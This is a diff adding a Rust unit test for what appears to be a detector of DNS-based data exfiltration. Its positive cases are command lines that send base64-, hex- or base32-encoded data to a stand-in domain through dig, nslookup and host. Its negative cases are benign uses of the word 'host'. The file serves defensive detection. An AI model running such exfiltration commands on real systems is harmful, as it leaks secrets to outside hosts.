@@ -649,6 +649,37 @@ fn dns_encoding_requires_encoded_data_sent_to_a_lookup() {
 }
 
 #[test]
+fn dns_encoding_needs_a_lookup_command_not_the_word_host() {
+    assert_matches(
+        "exfil.dns_encoding",
+        "command",
+        &[
+            "dig U3ludGhldGljU2VjcmV0VmFsdWU.example.invalid",
+            "nslookup U3ludGhldGljU2VjcmV0VmFsdWU.example.invalid",
+            "timeout 5 host U3ludGhldGljU2VjcmV0VmFsdWU.example.invalid",
+            "x=$(/usr/bin/host U3ludGhldGljU2VjcmV0VmFsdWU.example.invalid)",
+            "dig 68656c6c6f776f726c64.example.invalid",
+            "dig mzxw6ytboi2gk3tfmzqxezlt.example.invalid",
+            // Hexadecimal and base32 can hold letters alone.
+            "dig deadbeefcafefeeddeadbeefcafefeed.example.invalid",
+            "host onswg4tfoqqhmylmovssa43fmnzgk5a.example.invalid",
+            "sudo host onswgzltmvrxezlumfzxgzltonrxezlu.example.invalid",
+            "ssh jump.example.invalid host U3ludGhldGljU2VjcmV0VmFsdWU.example.invalid",
+            "bash -c 'host U3ludGhldGljU2VjcmV0VmFsdWU.example.invalid'",
+            "cd /tmp && host U3ludGhldGljU2VjcmV0VmFsdWU.example.invalid",
+        ],
+        &[
+            "psql --host developmentdatabasecluster.example.invalid --command 'SELECT 1'",
+            "tool --host U3ludGhldGljU2VjcmV0VmFsdWU",
+            "tool -host developmentdatabasecluster",
+            "ansible localhost developmentdatabasecluster",
+            "echo 'move this to the host developmentdatabasecluster'",
+            "git commit -m 'Run it on host developmentdatabasecluster'",
+        ],
+    );
+}
+
+#[test]
 fn filesystem_wipe_tags_home_root_and_disk_destruction() {
     assert_matches(
         "destructive.filesystem_wipe",
